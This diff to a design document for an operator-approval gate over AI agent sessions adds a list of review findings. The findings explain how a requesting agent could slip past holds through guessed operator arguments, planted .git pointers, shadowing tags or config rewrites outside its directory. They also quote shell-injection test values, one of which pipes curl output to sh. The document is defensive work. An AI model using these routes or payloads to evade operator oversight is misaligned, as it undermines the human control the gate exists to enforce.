@@ -435,13 +435,20 @@ it is:
   rung stays what was asked, because a clone writes its own `.git`. It is offered only when
   pptmstr locates its own repository where the request's is (`app._clone_source`), and for
   a worktree request only: a session in place is offered no clone.
-- *`checkout` is an operator argument.* `launchrequest.OPERATOR_ARGUMENTS`: accepted by
-  `stated` and carried to the release, in `request.json`'s `asked`, and absent from
-  `bus.REQUEST_SESSION`'s schema, so the requester is not told of it. A requester that
-  guesses it gets a row that shows the clone and says M1 is open, which the operator then
-  approves or not; nothing but pptmstr's own repository is ever cloned, whoever wrote the
-  call (a clone of anything else is a hold, `HoldKind.REFUSED`). Reversible: dropping the
-  argument leaves the hold and the rung remedy.
+- *`checkout` is an operator argument, and only the operator's.*
+  `launchrequest.OPERATOR_ARGUMENTS`: accepted by `stated` and carried to the release, and
+  absent from `bus.REQUEST_SESSION`'s schema, so the requester is not told of it. **The gate
+  takes it out of a requester's call** before the call parks
+  (`launchrequest.without_operator_arguments`, in `driver.AgentSession._gate_tool_use`), so
+  a requester that guesses it is a requester that omitted it: the own-repository hold and
+  both remedies, and nothing cloned. What the operator's press adds is then an edit of the
+  call, which the gate stamps (`_edited`, `is_edit` against the call as parked, reaching
+  the handler as `ByOperator.edited`), and the release refuses a clone plan whose call was
+  not edited (`_launch_from_request`). (The first build accepted a requester's own
+  `checkout=clone` and showed the clone row, which skipped the own-repository hold:
+  review finding F6.) Nothing but pptmstr's own repository is ever cloned, whoever wrote
+  the call (a clone of anything else is a hold, `HoldKind.REFUSED`). Reversible: dropping
+  the argument leaves the hold and the rung remedy.
 - *The release re-checks.* `bus` passes the call's `checkout` to the shell's plan
   (`_plan_requested`'s fifth argument), which plans a `NewClone` only from the reading the
   park kept and the source the park located (`_clone_source(known=True)` reads what
@@ -529,7 +536,7 @@ may be in no repository.
 | uncommitted changes, HEAD moved, base pin | no | nothing is copied; the row shows HEAD, as a fact, not a pin |
 | project settings (`launchrequest.project_hold`) | **yes, on the working tree** | the CLI loads `.claude/**` and `.mcp.json` from the directory as it is, committed or not. `project_hold` is pure over `(path, mode, size)` entries and a reader, so it takes them from `lstat` (no link followed) instead of `ls-tree`. Read again at the release, since there is no snapshot: that closes the window to the launch itself. A requester that can write the directory is the residue: a contained one cannot write `.claude/**` (the sandbox's protected paths, `launcher.refusal_for`), an uncontained one has each write reviewed |
 | `_below_requester` | **yes** | a directory below the requester's cwd can be rewritten between park and launch |
-| own repository | **yes, both**: `launcher.refusal_for(directory)` (cwd inside the checkout, the gate's files) and `_own_repository_refusal(main_root)` when the directory is a linked worktree | same reasons, same remedy |
+| own repository | **yes, three**: `launcher.refusal_for(directory)` (cwd inside the checkout, the gate's files), `_holds_own_repository(main_root)` for the repository the directory belongs to, and `_holds_own_trees(directory)` for a directory that *holds* pptmstr's checkout or the worktrees root | same reasons, same remedy |
 | git reach | **yes, wider** | in a *main* checkout a contained session writes the whole working tree and the `.git` (not `hooks/`, `config`); in a linked worktree the shared git directory as today. The row's `git_reach_said` says which |
 | a live session already in the directory | **new** | two sessions in one directory "get no protection" (`store._auto_depends`, quoted in D1). Warn, with the remedy "a worktree instead"; whether it holds is the operator's call (open below) |
 | the cap, depth 1, links, the rung and its sandbox, the dwell, S4 | yes | unchanged |
@@ -653,6 +660,70 @@ will then modify the state of the environment." Two tasks:
   with an admitted call in the same role from the root it over-attributes (stops the child) on
   purpose. Unmeasured against a live CLI, as is a stopped agent's behaviour under denied calls.
 - The hard cancel (`client.stop_task`) is out of scope.
+
+## Review findings, fixed and not
+
+An adversarial reviewer read the branch (nothing run) and each finding below was
+reproduced with a failing test before it was fixed (`tests/test_spinoff_review.py`, and
+`tests/test_spinoff_in_place.py` for the first two). Board task `review-fixes`.
+
+**Fixed.**
+
+- **F1, a directory above pptmstr's checkout.** A session in place is held at a rung that
+  writes unattended when its directory is pptmstr's own trees *or holds one*, or holds the
+  worktrees root (`app._holds_own_trees`, in `_own_in_place_refusal`):
+  `tree.lies_inside_checkout` answers only "inside", and a session's region is its
+  directory and everything below it. The same remedy (the lower rung) is offered. A
+  directory *below* the root, one worktree among others, is not held for that.
+- **F3, the layout read at park.** The release asks `worktree.detect` again, under
+  `untrusted`, and refuses a directory git no longer places as the row showed
+  (`_in_place_release_hold`), so a `.git` pointer planted after the park is caught. This is
+  the one git call the release makes; it runs before the rung is judged.
+- **F4, shell injection through a branch name.** The fetch command the reply and the
+  clone's row show is built once, every argument `shlex.quote`d
+  (`launchrequest.fetch_command`); and a requested branch holding a character a shell reads
+  (`launchrequest.SHELL_METACHARACTERS`) is refused by `stated`, with the reason on the
+  hold line. New Task still takes what the operator types. Tests use `x;id>/tmp/p;#` and
+  `x$(curl${IFS}-s${IFS}h|sh)`, read by `shlex`, not run by a shell.
+- **F5, a one-press remedy approved a plan the row never drew.** The held row draws, for
+  each remedy that approves in the press, the plan it would approve on one line
+  (`inbox.remedy_plans_said`: repository, base, placement, rung, and for a clone where the
+  branch is fetched from), and `review.apply_remedy` refuses the press until that plan has
+  been on screen, unbroken, for `ARM_DELAY_S` (`review.plan_refusal`,
+  `ReviewState.plan_shown`, reported by `inbox.request_resolution`). It is checked before
+  the draft is edited and in addition to the body's dwell. Not measured: that the line is
+  actually legible in a real frame; the tests draw through a fake ImGui.
+- **F6, the clone reachable by a guess.** See "Built (task `own-repo-clone`)" above: the
+  gate removes `checkout` from a requester's call, and the release refuses an unedited clone.
+  How the stamp reaches the release was read first: `_stamp_bus_call` overwrites `_edited`
+  with `is_edit(decision.edited_args, tool_input)`, the handler builds `ByOperator` from it.
+- **F8, a remedy's `base` was a bare branch name**, which `git rev-parse` resolves as
+  `refs/<name>`, then `refs/tags/<name>`, before `refs/heads/<name>`: a tag of the branch's
+  name, which a requester can make, would be what the operator approved. The remedies fill
+  `refs/heads/<name>` (`app._branch_ref`); the button's label keeps the short name, and the
+  row's "from <sha> (refs/heads/...)" shows the full one.
+
+**Known gaps, recorded and not fixed** (the reviewer's wording, then what is known).
+
+- **F2, `_below_requester` is the only guard against a rewrite between `untrusted`'s
+  config listing and the git call, and looks only below cwd.** A requester can `git init`
+  under `$TMPDIR` (outside its cwd) and rewrite that repository's `.git/config` between the
+  listing and the call. The reviewer names this a **new exposure of this branch**
+  (taken as read: `directory`, and a `repo` that is a worktree, name directories that are
+  not the requester's own, and nothing but `_below_requester` stands between the listing
+  and the call; not checked against the 11-24 record's own account of it). Whether the CLI's sandbox protects a repository created outside cwd later is
+  **unverified**. It needs the operator's M2-style measurement (a contained `Bash` writing
+  a `.git/config` it made outside its cwd, read off disk by the host leg), before anyone
+  relies on `untrusted` alone for a directory the requester can reach.
+- **F7, nested-stop attribution** (4c) can miss a child when siblings of one role reorder,
+  and a CLI-refused `Agent` call leaves a stale ledger entry. `stop_agent('all')` is exact;
+  a stop by role or address is an inference.
+- **F9, `untrusted` disables hooks only through `core.hooksPath=/dev/null`.** Hooks defined
+  in configuration (`hook.<name>.command`, in newer git) may ignore it. Safe on git 2.39.5,
+  the version measured; a newer git is unmeasured.
+- **F10, a clone's release does not re-check `HEAD` or uncommitted changes** as a
+  worktree's does (the base is a pinned object, so neither is asked of the source's
+  checkout; a clone is of the source's objects, not of its working tree).
 
 ## Decisions recorded
 
